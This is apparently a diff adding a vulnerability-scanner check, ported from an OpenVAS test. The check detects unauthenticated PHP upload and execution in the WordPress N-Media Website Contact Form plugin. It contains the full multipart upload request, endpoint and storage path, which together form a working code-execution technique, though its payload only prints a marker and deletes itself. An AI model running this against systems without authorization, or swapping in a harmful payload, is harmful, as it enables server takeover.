@@ -1,0 +1,111 @@
+# WordPress N-Media Website Contact Form plugin — unauthenticated file upload = PHP code execution
+#
+# The admin-ajax.php action nm_webcontact_upload_file of the N-Media Website Contact Form plugin accepts an
+# upload (field Filedata) without a login and stores it in wp-content/uploads/contact_files/ under a
+# "<number>-<name>" file name, where a .php file is run by the web server. The reply is JSON with
+# "status":"uploaded" and the stored file name.
+#
+# Detection (QoD 97, intrusive): under the web root, /wordpress and /wp, POST the multipart upload to
+# <dir>/wp-admin/admin-ajax.php (parts action=upload, Filedata, action=nm_webcontact_upload_file, as in the
+# source) with a random .php name and the content <?php print "NOCTIS".(A*B); $f = glob("*-<name>.php")[0];
+# unlink($f); die; ?> (A, B random). The reply must hold "status":"uploaded" and the stored name
+# "<number>-<name>.php". Then GET <dir>/wp-content/uploads/contact_files/<that name> must return NOCTIS<A*B>.
+# Only a server that runs the uploaded file computes the product. Like the source, the uploaded file deletes
+# itself the first time it runs (glob + unlink), so nothing stays on the target.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_wordpress_nmedia_website_contact_form_file_upload_vuln.nasl
+# (GPL-2.0-only); same upload request, same stored-name parsing and download path. Deviation: the benign proof
+# is a computed marker instead of phpinfo() output.
+uid: 391df09d-1e0c-4c12-be12-7da38e3d6ad2
+name: "WordPress N-Media Website Contact Form unauthenticated upload and PHP code execution"
+description: |
+  The nm_webcontact_upload_file action of the WordPress N-Media Website Contact Form plugin accepts file
+  uploads without any login and stores them in a web-served directory, so an uploaded PHP file can be run.
+
+  This check uploads a small PHP file whose output is the product of two random numbers, requests the stored
+  file from the contact_files directory, and reports the issue when the reply holds the product, which only
+  a server running the uploaded file can compute. The uploaded file removes itself when it runs.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, nmedia-website-contact-form, file-upload, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2015/gb_wordpress_nmedia_website_contact_form_file_upload_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let name = "noctis" + rand_hex(6);
+      let boundary = "----------------------------9aebb16b1ca1";
+      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); $f = glob(\"*-" + name + ".php\")[0]; unlink($f); die; ?>";
+      let sep = "--" + boundary + "\r\n";
+      let body = sep + "Content-Disposition: form-data; name=\"action\"\r\n\r\nupload\r\n"
+        + sep + "Content-Disposition: form-data; name=\"Filedata\"; filename=\"" + name + ".php\"\r\nContent-Type: application/octet-stream\r\n\r\n" + code + "\r\n\r\n"
+        + sep + "Content-Disposition: form-data; name=\"action\"\r\n\r\nnm_webcontact_upload_file\r\n"
+        + "--" + boundary + "--";
+      #{ want: "NOCTIS" + (a * b), name: name, boundary: boundary,
+         up_req: "Content-Length: " + body.len() + "\r\n\r\n" + body }
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-admin/admin-ajax.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.up_req}}"
+    timeout_secs: 10
+    store_as: up
+
+  - id: uploaded
+    action: script
+    store_as: u
+    code: |
+      let b = if up.connected && type_of(up.banner) == "string" { up.banner } else { "" };
+      let m = eregmatch("filename...([0-9]+-" + sc.name + "\\.php)", b);
+      if b.contains("status\":\"uploaded") && b.contains(" 200") && m.len() >= 2 { #{ ok: true, file: m[1] } } else { #{ ok: false, file: "" } }
+
+  - id: run-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/uploads/contact_files/{{u.file}} HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: u.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress N-Media Website Contact Form unauthenticated upload and PHP code execution"
+        description: "A PHP file uploaded through the N-Media Website Contact Form admin-ajax.php upload action without any login was stored in a web-served directory and run, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The test file removes itself when it runs."
+        remediation: "Remove or update the N-Media Website Contact Form plugin, and delete leftover files from wp-content/uploads/contact_files."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/wp-admin/admin-ajax.php stored an upload as {{u.file}}, and GET {{dir}}/wp-content/uploads/contact_files/{{u.file}} returned {{sc.want}}"
+      stop: true
